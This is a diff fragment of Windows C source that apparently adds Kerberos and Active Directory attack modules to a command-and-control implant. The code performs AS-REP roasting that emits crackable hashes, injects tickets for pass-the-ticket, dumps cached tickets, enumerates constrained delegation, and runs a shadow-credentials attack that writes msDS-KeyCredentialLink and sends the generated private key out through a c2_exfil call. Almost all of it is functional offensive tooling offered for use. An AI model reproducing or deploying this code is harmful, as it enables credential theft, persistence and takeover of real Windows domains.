+    body[bp++] = 0x03; body[bp++] = 5; body[bp++] = 0;
+    body[bp++] = 0x40; body[bp++] = 0x81; body[bp++] = 0x00; body[bp++] = 0x10;
+
+    /* [1] cname: SEQUENCE { [0] INT 1 (NT-PRINCIPAL), [1] SEQ { GeneralString } } */
+    {
+        unsigned char cn[512]; size_t cp = 0;
+        unsigned char name_seq[256]; size_t np = 0;
+        np += asn1_write_string(name_seq + np, 0x1b, user);
+        unsigned char name_outer[270]; size_t no = 0;
+        name_outer[no++] = 0x30;
+        no += asn1_write_len(name_outer + no, np);
+        memcpy(name_outer + no, name_seq, np); no += np;
+
+        unsigned char inner[300]; size_t ip = 0;
+        /* [0] name-type = 1 */
+        inner[ip++] = 0xa0;
+        unsigned char nt_int[8]; size_t ni = asn1_write_int(nt_int, 1);
+        ip += asn1_write_len(inner + ip, ni);
+        memcpy(inner + ip, nt_int, ni); ip += ni;
+        /* [1] name-string */
+        inner[ip++] = 0xa1;
+        ip += asn1_write_len(inner + ip, no);
+        memcpy(inner + ip, name_outer, no); ip += no;
+
+        cn[cp++] = 0x30;
+        cp += asn1_write_len(cn + cp, ip);
+        memcpy(cn + cp, inner, ip); cp += ip;
+
+        body[bp++] = 0xa1;
+        bp += asn1_write_len(body + bp, cp);
+        memcpy(body + bp, cn, cp); bp += cp;
+    }
+
+    /* [2] realm */
+    {
+        unsigned char rs[256]; size_t rl = asn1_write_string(rs, 0x1b, realm);
+        body[bp++] = 0xa2;
+        bp += asn1_write_len(body + bp, rl);
+        memcpy(body + bp, rs, rl); bp += rl;
+    }
+
+    /* [7] nonce */
+    {
+        DWORD nonce;
+        typedef NTSTATUS (NTAPI *pBCryptGenRandom)(void*,PUCHAR,ULONG,ULONG);
+        pBCryptGenRandom fn = (pBCryptGenRandom)GetProcAddress(GetModuleHandleA("bcrypt.dll"), "BCryptGenRandom");
+        if (fn) fn(NULL, (PUCHAR)&nonce, 4, 2);
+        else nonce = GetTickCount();
+        unsigned char ni[8]; size_t nl = asn1_write_int(ni, (int)nonce);
+        body[bp++] = 0xa7;
+        bp += asn1_write_len(body + bp, nl);
+        memcpy(body + bp, ni, nl); bp += nl;
+    }
+
+    /* [8] etype: SEQUENCE OF INT { 23, 17, 18 } */
+    {
+        unsigned char etypes[32]; size_t ep = 0;
+        ep += asn1_write_int(etypes + ep, 23);
+        ep += asn1_write_int(etypes + ep, 17);
+        ep += asn1_write_int(etypes + ep, 18);
+        unsigned char etype_seq[48]; size_t es = 0;
+        etype_seq[es++] = 0x30;
+        es += asn1_write_len(etype_seq + es, ep);
+        memcpy(etype_seq + es, etypes, ep); es += ep;
+
+        body[bp++] = 0xa8;
+        bp += asn1_write_len(body + bp, es);
+        memcpy(body + bp, etype_seq, es); bp += es;
+    }
+
+    /* wrap in KDC-REQ-BODY SEQUENCE */
+    unsigned char body_seq[2048]; size_t bs = 0;
+    body_seq[bs++] = 0x30;
+    bs += asn1_write_len(body_seq + bs, bp);
+    memcpy(body_seq + bs, body, bp); bs += bp;
+
+    /* build AS-REQ: SEQUENCE { [1] pvno=5, [2] msg-type=10, [4] req-body } */
+    unsigned char asreq[2048]; size_t ap = 0;
+    /* [1] pvno */
+    { unsigned char vi[8]; size_t vl = asn1_write_int(vi, 5);
+      asreq[ap++] = 0xa1; ap += asn1_write_len(asreq + ap, vl);
+      memcpy(asreq + ap, vi, vl); ap += vl; }
+    /* [2] msg-type */
+    { unsigned char mi[8]; size_t ml = asn1_write_int(mi, 10);
+      asreq[ap++] = 0xa2; ap += asn1_write_len(asreq + ap, ml);
+      memcpy(asreq + ap, mi, ml); ap += ml; }
+    /* [4] req-body */
+    asreq[ap++] = 0xa4;
+    ap += asn1_write_len(asreq + ap, bs);
+    memcpy(asreq + ap, body_seq, bs); ap += bs;
+
+    /* SEQUENCE wrapper */
+    unsigned char seq[2200]; size_t sp = 0;
+    seq[sp++] = 0x30;
+    sp += asn1_write_len(seq + sp, ap);
+    memcpy(seq + sp, asreq, ap); sp += ap;
+
+    /* APPLICATION 10 wrapper */
+    if (1 + asn1_len_bytes(sp) + sp > out_sz) return 0;
+    size_t op = 0;
+    out[op++] = 0x6a; /* APPLICATION 10 constructed */
+    op += asn1_write_len(out + op, sp);
+    memcpy(out + op, seq, sp); op += sp;
+    return op;
+}
+
+static int parse_asrep_hash(const unsigned char *rep, size_t rep_len,
+                            int *out_etype, const unsigned char **out_cipher, size_t *out_cipher_len) {
+    /* AS-REP is APPLICATION 11 */
+    unsigned char tag;
+    der_t app;
+    if (der_enter(rep, rep_len, &tag, &app) < 0) return -1;
+    if ((tag & 0x1f) != 11 && tag != 0x6b) return -1;
+
+    der_t seq;
+    if (der_enter(app.data, app.len, &tag, &seq) < 0 || tag != 0x30) return -1;
+
+    /* find [6] enc-part */
+    der_t enc_ctx;
+    if (der_find_ctx(seq.data, seq.len, 6, &enc_ctx) < 0) return -1;
+
+    der_t enc_seq;
+    if (der_enter(enc_ctx.data, enc_ctx.len, &tag, &enc_seq) < 0 || tag != 0x30) return -1;
+
+    der_t etype_ctx;
+    if (der_find_ctx(enc_seq.data, enc_seq.len, 0, &etype_ctx) < 0) return -1;
+    int etype;
+    if (der_get_int(etype_ctx.data, etype_ctx.len, &etype) < 0) return -1;
+
+    der_t cipher_ctx;
+    if (der_find_ctx(enc_seq.data, enc_seq.len, 2, &cipher_ctx) < 0) return -1;
+    der_t cipher_oct;
+    if (der_enter(cipher_ctx.data, cipher_ctx.len, &tag, &cipher_oct) < 0 || tag != 0x04) return -1;
+
+    *out_etype = etype;
+    *out_cipher = cipher_oct.data;
+    *out_cipher_len = cipher_oct.len;
+    return 0;
+}
+
+static void do_asreproast(void) {
+    if (krb_ldap_connect() < 0) {
+        krb_append("{\"error\":\"LDAP connect failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    /* find users with DONT_REQUIRE_PREAUTH (0x400000) */
+    char *attrs[] = {"sAMAccountName", NULL};
+    char filter[] = "(&(objectCategory=person)(objectClass=user)"
+                    "(userAccountControl:1.2.840.113556.1.4.803:=4194304)"
+                    "(!(userAccountControl:1.2.840.113556.1.4.803:=2)))";
+
+    LDAPMessage *res = NULL;
+    ULONG rc = ldap_search_sA(krb_ldap, krb_base_dn, LDAP_SCOPE_SUBTREE, filter, attrs, 0, &res);
+    if (rc != LDAP_SUCCESS || !res) {
+        krb_append("{\"error\":\"LDAP search failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    char realm[256];
+    strncpy(realm, krb_domain, sizeof(realm) - 1);
+    for (char *r = realm; *r; r++) *r = (char)toupper((unsigned char)*r);
+
+    /* resolve DC IP */
+    PDOMAIN_CONTROLLER_INFOA dci = NULL;
+    DsGetDcNameA(NULL, NULL, NULL, NULL,
+                 DS_DIRECTORY_SERVICE_REQUIRED | DS_IP_REQUIRED, &dci);
+    char dc_ip[64] = {0};
+    if (dci && dci->DomainControllerAddress) {
+        char *a = dci->DomainControllerAddress;
+        while (*a == '\\') a++;
+        strncpy(dc_ip, a, sizeof(dc_ip) - 1);
+    }
+    if (dci) NetApiBufferFree(dci);
+
+    if (!dc_ip[0]) {
+        ldap_msgfree(res);
+        krb_append("{\"error\":\"Cannot resolve DC IP\"}\n");
+        krb_flush();
+        return;
+    }
+
+    int count = 0;
+    krb_append("{\"type\":\"asreproast\",\"hashes\":[\n");
+
+    for (LDAPMessage *e = ldap_first_entry(krb_ldap, res); e; e = ldap_next_entry(krb_ldap, e)) {
+        char *user = krb_get_attr(e, "sAMAccountName");
+        if (!user) continue;
+        char user_copy[256];
+        strncpy(user_copy, user, sizeof(user_copy) - 1);
+        user_copy[sizeof(user_copy) - 1] = '\0';
+
+        unsigned char asreq[4096];
+        size_t asreq_len = build_as_req(asreq, sizeof(asreq), user_copy, realm);
+        if (asreq_len == 0) continue;
+
+        /* send to DC:88 via TCP (4-byte big-endian length prefix) */
+        WSADATA wsa;
+        WSAStartup(MAKEWORD(2, 2), &wsa);
+        SOCKET s = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+        if (s == INVALID_SOCKET) continue;
+
+        struct sockaddr_in sa;
+        memset(&sa, 0, sizeof(sa));
+        sa.sin_family = AF_INET;
+        sa.sin_port = htons(88);
+        sa.sin_addr.s_addr = inet_addr(dc_ip);
+        if (sa.sin_addr.s_addr == INADDR_NONE) {
+            struct hostent *he = gethostbyname(dc_ip);
+            if (he) memcpy(&sa.sin_addr, he->h_addr, 4);
+        }
+
+        if (connect(s, (struct sockaddr *)&sa, sizeof(sa)) != 0) {
+            closesocket(s); continue;
+        }
+
+        /* TCP Kerberos framing: 4-byte big-endian length */
+        unsigned char len_hdr[4];
+        len_hdr[0] = (unsigned char)(asreq_len >> 24);
+        len_hdr[1] = (unsigned char)(asreq_len >> 16);
+        len_hdr[2] = (unsigned char)(asreq_len >> 8);
+        len_hdr[3] = (unsigned char)(asreq_len);
+        send(s, (char *)len_hdr, 4, 0);
+        send(s, (char *)asreq, (int)asreq_len, 0);
+
+        /* receive response */
+        unsigned char resp_hdr[4];
+        int rd = recv(s, (char *)resp_hdr, 4, MSG_WAITALL);
+        if (rd == 4) {
+            size_t resp_len = ((size_t)resp_hdr[0] << 24) | ((size_t)resp_hdr[1] << 16) |
+                              ((size_t)resp_hdr[2] << 8) | resp_hdr[3];
+            if (resp_len > 0 && resp_len < 65536) {
+                unsigned char *resp = (unsigned char *)malloc(resp_len);
+                if (resp) {
+                    size_t total = 0;
+                    while (total < resp_len) {
+                        rd = recv(s, (char *)resp + total, (int)(resp_len - total), 0);
+                        if (rd <= 0) break;
+                        total += rd;
+                    }
+                    if (total == resp_len) {
+                        int etype;
+                        const unsigned char *cipher;
+                        size_t cipher_len;
+                        if (parse_asrep_hash(resp, resp_len, &etype, &cipher, &cipher_len) == 0) {
+                            if (count > 0) krb_append(",\n");
+                            char *ck_hex = (char *)malloc(cipher_len * 2 + 2);
+                            char *ed_hex = (char *)malloc(cipher_len * 2 + 2);
+                            if (ck_hex && ed_hex && cipher_len >= 16) {
+                                if (etype == 23) {
+                                    hex_encode(cipher, 16, ck_hex, cipher_len * 2 + 2);
+                                    hex_encode(cipher + 16, cipher_len - 16, ed_hex, cipher_len * 2 + 2);
+                                } else {
+                                    size_t ck_sz = 12;
+                                    hex_encode(cipher + cipher_len - ck_sz, ck_sz, ck_hex, cipher_len * 2 + 2);
+                                    hex_encode(cipher, cipher_len - ck_sz, ed_hex, cipher_len * 2 + 2);
+                                }
+                                krb_append("\"$krb5asrep$%d$%s@%s:%s$%s\"", etype, user_copy, realm, ck_hex, ed_hex);
+                                count++;
+                            }
+                            free(ck_hex);
+                            free(ed_hex);
+                        }
+                    }
+                    free(resp);
+                }
+            }
+        }
+        closesocket(s);
+    }
+
+    ldap_msgfree(res);
+    krb_append("\n],\"count\":%d}\n", count);
+    krb_flush();
+}
+
+/* ── Pass-the-Ticket ── */
+
+/* base64 decode for kirbi injection */
+static const unsigned char _kb64[256] = {
+    ['A']=0,['B']=1,['C']=2,['D']=3,['E']=4,['F']=5,['G']=6,['H']=7,
+    ['I']=8,['J']=9,['K']=10,['L']=11,['M']=12,['N']=13,['O']=14,['P']=15,
+    ['Q']=16,['R']=17,['S']=18,['T']=19,['U']=20,['V']=21,['W']=22,['X']=23,
+    ['Y']=24,['Z']=25,['a']=26,['b']=27,['c']=28,['d']=29,['e']=30,['f']=31,
+    ['g']=32,['h']=33,['i']=34,['j']=35,['k']=36,['l']=37,['m']=38,['n']=39,
+    ['o']=40,['p']=41,['q']=42,['r']=43,['s']=44,['t']=45,['u']=46,['v']=47,
+    ['w']=48,['x']=49,['y']=50,['z']=51,['0']=52,['1']=53,['2']=54,['3']=55,
+    ['4']=56,['5']=57,['6']=58,['7']=59,['8']=60,['9']=61,['+']=62,['/']=63,
+};
+
+static unsigned char *kb64_decode(const char *in, size_t *out_len) {
+    size_t ilen = strlen(in);
+    if (ilen == 0) return NULL;
+    size_t olen = (ilen / 4) * 3;
+    if (in[ilen - 1] == '=') olen--;
+    if (ilen > 1 && in[ilen - 2] == '=') olen--;
+    unsigned char *out = (unsigned char *)malloc(olen);
+    if (!out) return NULL;
+    size_t i = 0, j = 0;
+    while (i < ilen) {
+        unsigned int a = _kb64[(unsigned char)in[i++]];
+        unsigned int b = (i < ilen) ? _kb64[(unsigned char)in[i++]] : 0;
+        unsigned int c = (i < ilen) ? _kb64[(unsigned char)in[i++]] : 0;
+        unsigned int d = (i < ilen) ? _kb64[(unsigned char)in[i++]] : 0;
+        unsigned int triple = (a << 18) | (b << 12) | (c << 6) | d;
+        if (j < olen) out[j++] = (triple >> 16) & 0xFF;
+        if (j < olen) out[j++] = (triple >> 8) & 0xFF;
+        if (j < olen) out[j++] = triple & 0xFF;
+    }
+    *out_len = olen;
+    return out;
+}
+
+#ifndef KERB_SUBMIT_TKT_REQUEST_val
+#define KERB_SUBMIT_TKT_REQUEST_val 21
+#endif
+
+typedef struct {
+    KERB_PROTOCOL_MESSAGE_TYPE MessageType;
+    LUID LogonId;
+    ULONG Flags;
+    ULONG Key1Length;
+    ULONG Key1Offset;
+    ULONG Key2Length;
+    ULONG Key2Offset;
+    ULONG TicketLength;
+    ULONG TicketOffset;
+} KERB_SUBMIT_TKT_REQUEST_STRUCT;
+
+static void do_ptt(const char *b64_kirbi) {
+    size_t kirbi_len = 0;
+    unsigned char *kirbi = kb64_decode(b64_kirbi, &kirbi_len);
+    if (!kirbi || kirbi_len == 0) {
+        krb_append("{\"error\":\"Invalid base64 kirbi\"}\n");
+        krb_flush();
+        return;
+    }
+
+    HANDLE hLsa = NULL;
+    NTSTATUS status = LsaConnectUntrusted(&hLsa);
+    if (status != 0) {
+        krb_append("{\"error\":\"LsaConnectUntrusted failed: 0x%08x\"}\n", (unsigned int)status);
+        free(kirbi);
+        krb_flush();
+        return;
+    }
+
+    STRING kerbName;
+    kerbName.Buffer = "Kerberos";
+    kerbName.Length = 8;
+    kerbName.MaximumLength = 9;
+    ULONG packageId = 0;
+    status = LsaLookupAuthenticationPackage(hLsa, &kerbName, &packageId);
+    if (status != 0) {
+        krb_append("{\"error\":\"LsaLookupAuthenticationPackage failed: 0x%08x\"}\n", (unsigned int)status);
+        LsaDeregisterLogonProcess(hLsa);
+        free(kirbi);
+        krb_flush();
+        return;
+    }
+
+    size_t req_sz = sizeof(KERB_SUBMIT_TKT_REQUEST_STRUCT) + kirbi_len;
+    unsigned char *req_buf = (unsigned char *)calloc(1, req_sz);
+    if (!req_buf) { LsaDeregisterLogonProcess(hLsa); free(kirbi); return; }
+
+    KERB_SUBMIT_TKT_REQUEST_STRUCT *req = (KERB_SUBMIT_TKT_REQUEST_STRUCT *)req_buf;
+    req->MessageType = (KERB_PROTOCOL_MESSAGE_TYPE)KERB_SUBMIT_TKT_REQUEST_val;
+    req->TicketLength = (ULONG)kirbi_len;
+    req->TicketOffset = sizeof(KERB_SUBMIT_TKT_REQUEST_STRUCT);
+    memcpy(req_buf + sizeof(KERB_SUBMIT_TKT_REQUEST_STRUCT), kirbi, kirbi_len);
+
+    PVOID response = NULL;
+    ULONG resp_len = 0;
+    NTSTATUS sub_status = 0;
+    status = LsaCallAuthenticationPackage(hLsa, packageId, req_buf, (ULONG)req_sz,
+                                          &response, &resp_len, &sub_status);
+
+    if (status == 0 && sub_status == 0) {
+        krb_append("{\"type\":\"ptt\",\"status\":\"ok\",\"msg\":\"Ticket injected successfully\"}\n");
+    } else {
+        krb_append("{\"type\":\"ptt\",\"status\":\"error\",\"ntstatus\":\"0x%08x\",\"sub\":\"0x%08x\"}\n",
+                   (unsigned int)status, (unsigned int)sub_status);
+    }
+
+    if (response) LsaFreeReturnBuffer(response);
+    LsaDeregisterLogonProcess(hLsa);
+    free(req_buf);
+    free(kirbi);
+    krb_flush();
+}
+
+/* ── Dump cached tickets ── */
+
+static void do_dump_tickets(void) {
+    HANDLE hLsa = NULL;
+    NTSTATUS status = LsaConnectUntrusted(&hLsa);
+    if (status != 0) {
+        krb_append("{\"error\":\"LsaConnectUntrusted failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    STRING kerbName;
+    kerbName.Buffer = "Kerberos";
+    kerbName.Length = 8;
+    kerbName.MaximumLength = 9;
+    ULONG packageId = 0;
+    status = LsaLookupAuthenticationPackage(hLsa, &kerbName, &packageId);
+    if (status != 0) {
+        LsaDeregisterLogonProcess(hLsa);
+        krb_append("{\"error\":\"Lookup Kerberos package failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    KERB_QUERY_TKT_CACHE_REQUEST cacheReq;
+    memset(&cacheReq, 0, sizeof(cacheReq));
+    cacheReq.MessageType = KerbQueryTicketCacheMessage;
+
+    PVOID response = NULL;
+    ULONG resp_len = 0;
+    NTSTATUS sub_status = 0;
+    status = LsaCallAuthenticationPackage(hLsa, packageId, &cacheReq, sizeof(cacheReq),
+                                          &response, &resp_len, &sub_status);
+
+    krb_append("{\"type\":\"tickets\",\"tickets\":[");
+
+    if (status == 0 && sub_status == 0 && response) {
+        KERB_QUERY_TKT_CACHE_RESPONSE *cache = (KERB_QUERY_TKT_CACHE_RESPONSE *)response;
+        for (ULONG i = 0; i < cache->CountOfTickets; i++) {
+            KERB_TICKET_CACHE_INFO *ti = &cache->Tickets[i];
+            if (i > 0) krb_append(",");
+            /* extract server name */
+            char srv[512] = {0};
+            if (ti->ServerName.Buffer && ti->ServerName.Length > 0) {
+                int len = WideCharToMultiByte(CP_UTF8, 0, ti->ServerName.Buffer,
+                    ti->ServerName.Length / sizeof(WCHAR), srv, sizeof(srv) - 1, NULL, NULL);
+                srv[len] = '\0';
+            }
+            char realm_str[256] = {0};
+            if (ti->RealmName.Buffer && ti->RealmName.Length > 0) {
+                int len = WideCharToMultiByte(CP_UTF8, 0, ti->RealmName.Buffer,
+                    ti->RealmName.Length / sizeof(WCHAR), realm_str, sizeof(realm_str) - 1, NULL, NULL);
+                realm_str[len] = '\0';
+            }
+            krb_append("{\"server\":\"%s\",\"realm\":\"%s\",\"etype\":%d,\"flags\":\"0x%08x\"}",
+                       srv, realm_str, (int)ti->EncryptionType, (unsigned int)ti->TicketFlags);
+        }
+    }
+
+    krb_append("],\"count\":%d}\n",
+        (status == 0 && response) ? (int)((KERB_QUERY_TKT_CACHE_RESPONSE *)response)->CountOfTickets : 0);
+
+    if (response) LsaFreeReturnBuffer(response);
+    LsaDeregisterLogonProcess(hLsa);
+    krb_flush();
+}
+
+/* ── Gap 11: Shadow Credentials ── */
+
+static void sha256_hash(const unsigned char *data, size_t len,
+                        unsigned char *out) {
+    BCRYPT_ALG_HANDLE hAlg = NULL;
+    BCRYPT_HASH_HANDLE hHash = NULL;
+    BCryptOpenAlgorithmProvider(&hAlg, BCRYPT_SHA256_ALGORITHM, NULL, 0);
+    if (!hAlg) return;
+    BCryptCreateHash(hAlg, &hHash, NULL, 0, NULL, 0, 0);
+    if (hHash) {
+        BCryptHashData(hHash, (PUCHAR)data, (ULONG)len, 0);
+        BCryptFinishHash(hHash, out, 32, 0);
+        BCryptDestroyHash(hHash);
+    }
+    BCryptCloseAlgorithmProvider(hAlg, 0);
+}
+
+static int gen_rsa_keypair(unsigned char **pub_der, DWORD *pub_len,
+                           unsigned char **priv_blob, DWORD *priv_len) {
+    BCRYPT_ALG_HANDLE hAlg = NULL;
+    BCRYPT_KEY_HANDLE hKey = NULL;
+    if (BCryptOpenAlgorithmProvider(&hAlg, BCRYPT_RSA_ALGORITHM, NULL, 0) != 0)
+        return -1;
+    if (BCryptGenerateKeyPair(hAlg, &hKey, 2048, 0) != 0) {
+        BCryptCloseAlgorithmProvider(hAlg, 0);
+        return -1;
+    }
+    if (BCryptFinalizeKeyPair(hKey, 0) != 0) {
+        BCryptDestroyKey(hKey);
+        BCryptCloseAlgorithmProvider(hAlg, 0);
+        return -1;
+    }
+
+    DWORD sz = 0;
+    BCryptExportKey(hKey, NULL, BCRYPT_RSAPUBLIC_BLOB, NULL, 0, &sz, 0);
+    *pub_der = (unsigned char *)malloc(sz);
+    if (BCryptExportKey(hKey, NULL, BCRYPT_RSAPUBLIC_BLOB, *pub_der, sz, pub_len, 0) != 0) {
+        free(*pub_der);
+        BCryptDestroyKey(hKey);
+        BCryptCloseAlgorithmProvider(hAlg, 0);
+        return -1;
+    }
+
+    sz = 0;
+    BCryptExportKey(hKey, NULL, BCRYPT_RSAFULLPRIVATE_BLOB, NULL, 0, &sz, 0);
+    *priv_blob = (unsigned char *)malloc(sz);
+    if (BCryptExportKey(hKey, NULL, BCRYPT_RSAFULLPRIVATE_BLOB, *priv_blob, sz, priv_len, 0) != 0) {
+        free(*pub_der);
+        free(*priv_blob);
+        BCryptDestroyKey(hKey);
+        BCryptCloseAlgorithmProvider(hAlg, 0);
+        return -1;
+    }
+
+    BCryptDestroyKey(hKey);
+    BCryptCloseAlgorithmProvider(hAlg, 0);
+    return 0;
+}
+
+#define KC_VERSION       0x0200
+#define KC_KEY_MATERIAL  0x0003
+#define KC_KEY_USAGE     0x0004
+#define KC_KEY_SOURCE    0x0005
+#define KC_KEY_ID        0x0001
+#define KC_DEVICE_ID     0x0007
+#define KC_CREATION_TIME 0x0009
+#define KC_LAST_LOGON    0x000A
+
+static int build_key_credential(const unsigned char *pub_key, DWORD pub_len,
+                                const GUID *device_id,
+                                unsigned char **out, DWORD *out_len) {
+    unsigned char key_id[32];
+    sha256_hash(pub_key, pub_len, key_id);
+
+    FILETIME ft;
+    GetSystemTimeAsFileTime(&ft);
+
+    DWORD total = 4;
+    total += 4 + pub_len;
+    total += 4 + 1;
+    total += 4 + 1;
+    total += 4 + 32;
+    total += 4 + 16;
+    total += 4 + 8;
+    total += 4 + 8;
+
+    *out = (unsigned char *)malloc(total);
+    if (!*out) return -1;
+    unsigned char *p = *out;
+
+    *(WORD *)p = KC_VERSION; p += 2;
+    *(WORD *)p = 0; p += 2;
+
+    *(WORD *)p = KC_KEY_ID; p += 2;
+    *(WORD *)p = 32; p += 2;
+    memcpy(p, key_id, 32); p += 32;
+
+    *(WORD *)p = KC_KEY_MATERIAL; p += 2;
+    *(WORD *)p = (WORD)pub_len; p += 2;
+    memcpy(p, pub_key, pub_len); p += pub_len;
+
+    *(WORD *)p = KC_KEY_USAGE; p += 2;
+    *(WORD *)p = 1; p += 2;
+    *p = 0x01; p += 1;
+
+    *(WORD *)p = KC_KEY_SOURCE; p += 2;
+    *(WORD *)p = 1; p += 2;
+    *p = 0x00; p += 1;
+
+    *(WORD *)p = KC_DEVICE_ID; p += 2;
+    *(WORD *)p = 16; p += 2;
+    memcpy(p, device_id, 16); p += 16;
+
+    *(WORD *)p = KC_CREATION_TIME; p += 2;
+    *(WORD *)p = 8; p += 2;
+    memcpy(p, &ft, 8); p += 8;
+
+    *(WORD *)p = KC_LAST_LOGON; p += 2;
+    *(WORD *)p = 8; p += 2;
+    memcpy(p, &ft, 8); p += 8;
+
+    *out_len = (DWORD)(p - *out);
+    return 0;
+}
+
+static void do_shadow_creds(const char *target) {
+    if (krb_ldap_connect() != 0) {
+        krb_append("{\"error\":\"LDAP connect failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    char filter[512];
+    snprintf(filter, sizeof(filter), "(sAMAccountName=%s)", target);
+    char *attrs[] = { "distinguishedName", "msDS-KeyCredentialLink", NULL };
+    LDAPMessage *res = NULL;
+    ULONG rc = ldap_search_sA(krb_ldap, krb_base_dn, LDAP_SCOPE_SUBTREE,
+                               filter, attrs, 0, &res);
+    if (rc != LDAP_SUCCESS || !res) {
+        krb_append("{\"error\":\"Target not found: %s\"}\n", target);
+        krb_flush();
+        return;
+    }
+
+    LDAPMessage *entry = ldap_first_entry(krb_ldap, res);
+    if (!entry) {
+        krb_append("{\"error\":\"No entry for %s\"}\n", target);
+        ldap_msgfree(res);
+        krb_flush();
+        return;
+    }
+
+    char *dn = ldap_get_dnA(krb_ldap, entry);
+    if (!dn) {
+        ldap_msgfree(res);
+        krb_append("{\"error\":\"Cannot get DN\"}\n");
+        krb_flush();
+        return;
+    }
+
+    unsigned char *pub_key = NULL, *priv_key = NULL;
+    DWORD pub_len = 0, priv_len = 0;
+    if (gen_rsa_keypair(&pub_key, &pub_len, &priv_key, &priv_len) != 0) {
+        ldap_memfreeA(dn);
+        ldap_msgfree(res);
+        krb_append("{\"error\":\"RSA keygen failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    GUID device_id;
+    BCryptGenRandom(NULL, (PUCHAR)&device_id, sizeof(device_id),
+                    BCRYPT_USE_SYSTEM_PREFERRED_RNG);
+
+    unsigned char *kc_blob = NULL;
+    DWORD kc_len = 0;
+    if (build_key_credential(pub_key, pub_len, &device_id,
+                             &kc_blob, &kc_len) != 0) {
+        free(pub_key); free(priv_key);
+        ldap_memfreeA(dn);
+        ldap_msgfree(res);
+        krb_append("{\"error\":\"KeyCredential build failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    char dn_with_bin[8192];
+    char hex_buf[4096];
+    hex_encode(kc_blob, kc_len, hex_buf, sizeof(hex_buf));
+    snprintf(dn_with_bin, sizeof(dn_with_bin), "B:%u:%s:%s",
+             (unsigned)(kc_len * 2), hex_buf, dn);
+
+    char *vals[2] = { dn_with_bin, NULL };
+    LDAPModA mod_add;
+    mod_add.mod_op = LDAP_MOD_ADD;
+    mod_add.mod_type = "msDS-KeyCredentialLink";
+    mod_add.mod_vals.modv_strvals = vals;
+    LDAPModA *mods[2] = { &mod_add, NULL };
+
+    rc = ldap_modify_sA(krb_ldap, dn, mods);
+
+    if (rc == LDAP_SUCCESS) {
+        c2_exfil("SHADOW_CRED_PRIVKEY", (const char *)priv_key, priv_len);
+
+        char device_hex[64];
+        snprintf(device_hex, sizeof(device_hex),
+            "%08lx-%04x-%04x-%02x%02x-%02x%02x%02x%02x%02x%02x",
+            device_id.Data1, device_id.Data2, device_id.Data3,
+            device_id.Data4[0], device_id.Data4[1],
+            device_id.Data4[2], device_id.Data4[3],
+            device_id.Data4[4], device_id.Data4[5],
+            device_id.Data4[6], device_id.Data4[7]);
+
+        krb_append("{\"type\":\"shadow_creds\",\"target\":\"%s\","
+                   "\"status\":\"added\",\"device_id\":\"%s\","
+                   "\"key_size\":2048,\"privkey_exfil\":true}\n",
+                   target, device_hex);
+    } else {
+        krb_append("{\"type\":\"shadow_creds\",\"target\":\"%s\","
+                   "\"status\":\"failed\",\"ldap_error\":%lu}\n",
+                   target, rc);
+    }
+
+    free(kc_blob);
+    free(pub_key);
+    free(priv_key);
+    ldap_memfreeA(dn);
+    ldap_msgfree(res);
+    krb_flush();
+}
+
+static void do_remove_shadow_creds(const char *target) {
+    if (krb_ldap_connect() != 0) {
+        krb_append("{\"error\":\"LDAP connect failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    char filter[512];
+    snprintf(filter, sizeof(filter), "(sAMAccountName=%s)", target);
+    char *attrs[] = { "distinguishedName", NULL };
+    LDAPMessage *res = NULL;
+    ULONG rc = ldap_search_sA(krb_ldap, krb_base_dn, LDAP_SCOPE_SUBTREE,
+                               filter, attrs, 0, &res);
+    if (rc != LDAP_SUCCESS || !res) {
+        krb_append("{\"error\":\"Target not found\"}\n");
+        krb_flush();
+        return;
+    }
+
+    LDAPMessage *entry = ldap_first_entry(krb_ldap, res);
+    char *dn = entry ? ldap_get_dnA(krb_ldap, entry) : NULL;
+    if (!dn) {
+        ldap_msgfree(res);
+        krb_append("{\"error\":\"Cannot get DN\"}\n");
+        krb_flush();
+        return;
+    }
+
+    char *empty_vals[1] = { NULL };
+    LDAPModA mod_del;
+    mod_del.mod_op = LDAP_MOD_DELETE;
+    mod_del.mod_type = "msDS-KeyCredentialLink";
+    mod_del.mod_vals.modv_strvals = empty_vals;
+    LDAPModA *mods[2] = { &mod_del, NULL };
+
+    rc = ldap_modify_sA(krb_ldap, dn, mods);
+    krb_append("{\"type\":\"shadow_creds_remove\",\"target\":\"%s\","
+               "\"status\":\"%s\"}\n",
+               target, rc == LDAP_SUCCESS ? "removed" : "failed");
+
+    ldap_memfreeA(dn);
+    ldap_msgfree(res);
+    krb_flush();
+}
+
+/* ── Gap 78: Constrained Delegation Abuse ── */
+
+static void do_find_constrained(void) {
+    if (krb_ldap_connect() != 0) {
+        krb_append("{\"error\":\"LDAP connect failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    char *attrs[] = { "sAMAccountName", "msDS-AllowedToDelegateTo",
+                      "userAccountControl", "distinguishedName", NULL };
+    char filter[] = "(msDS-AllowedToDelegateTo=*)";
+    LDAPMessage *res = NULL;
+    ULONG rc = ldap_search_sA(krb_ldap, krb_base_dn, LDAP_SCOPE_SUBTREE,
+                               filter, attrs, 0, &res);
+    if (rc != LDAP_SUCCESS) {
+        krb_append("{\"error\":\"LDAP search failed\"}\n");
+        krb_flush();
+        return;
+    }
+
+    krb_append("{\"type\":\"constrained_delegation\",\"results\":[");
+    int first = 1;
+    for (LDAPMessage *e = ldap_first_entry(krb_ldap, res); e;
+         e = ldap_next_entry(krb_ldap, e)) {
+        char **vals = ldap_get_valuesA(krb_ldap, e, "sAMAccountName");
+        if (!vals || !vals[0]) { ldap_value_freeA(vals); continue; }
+        char name[256]; strncpy(name, vals[0], 255); name[255] = '\0';
+        ldap_value_freeA(vals);
+
+        char **spns = ldap_get_valuesA(krb_ldap, e, "msDS-AllowedToDelegateTo");
+        if (!spns) continue;
+
+        if (!first) krb_append(",");
+        first = 0;
+        krb_append("{\"account\":\"%s\",\"delegateTo\":[", name);
+        for (int i = 0; spns[i]; i++) {
+            if (i > 0) krb_append(",");
+            krb_append("\"%s\"", spns[i]);
+        }
+        krb_append("]}");
+        ldap_value_freeA(spns);
+    }
+    ldap_msgfree(res);
+    krb_append("]}\n");
+    krb_flush();
+}
+
